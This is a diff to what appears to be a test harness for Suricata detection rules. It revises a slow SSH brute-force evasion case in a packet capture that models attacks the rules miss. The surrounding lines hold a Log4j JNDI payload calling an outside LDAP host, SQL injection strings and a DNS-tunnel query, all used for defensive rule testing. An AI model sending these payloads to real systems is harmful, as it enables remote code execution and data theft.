@@ -18,7 +18,7 @@ CASES = [
     ("Log4j lookup in the URL, not a header", "203.0.113.102", 1000005, False, "rule reads headers only"),
     ("SQL injection with comments instead of spaces", "203.0.113.103", 1000006, False, "rule expects spaces or plus signs"),
     ("SQL injection with quoted text ('a'='a')", "203.0.113.104", 1000006, True, "added in rev 2"),
-    ("Slow SSH guessing, 4 tries 30 seconds apart", "203.0.113.105", 1000003, False, "only 4 attempts; rule needs 5"),
+    ("Slow SSH guessing, one try every 20 seconds", "203.0.113.105", 1000003, False, "at most 4 fall in any 60 seconds; rule needs 5"),
     ("SSH guessing from 8 addresses, one try each", "203.0.113.110", 1000003, False, "counter follows one source"),
     ("DNS tunnel with 40-character labels", "192.0.2.106", 1000008, False, "rule needs 50 or more"),
     ("Password sent as JSON over plain HTTP", "192.0.2.107", 1000004, False, "rule reads form fields only"),
@@ -41,11 +41,10 @@ def build(path: str) -> None:
     get(w, "203.0.113.102", 42002, b"/?x=$%7Bjndi:ldap://198.51.100.200/a%7D")
     get(w, "203.0.113.103", 42003, b"/i.php?id=1%27/**/or/**/1=1")
     get(w, "203.0.113.104", 42004, b"/i.php?id=1%27%20or%20%27a%27=%27a")
-    # Four tries, 30s apart: an attacker throttling below the rule's 5-in-60
-    # count. Deliberately fewer than 5 so the miss is deterministic across
-    # Suricata builds, not a timing coincidence at the window boundary.
-    for i in range(4):
-        syn(w, "203.0.113.105", 57000 + i, 30.0)
+    # Eight tries over 140 seconds. This only gives a stable answer when Suricata
+    # reads the capture in one thread: see suricata() in test_rules.py.
+    for i in range(8):
+        syn(w, "203.0.113.105", 57000 + i, 20.0)
     for i in range(8):
         syn(w, f"203.0.113.{110 + i}", 57100 + i, 1.0)
     dns_query(w, "192.0.2.106", "198.51.100.1", 53001, "a" * 40 + "." + "b" * 40 + ".t.example-bad.org", 401)
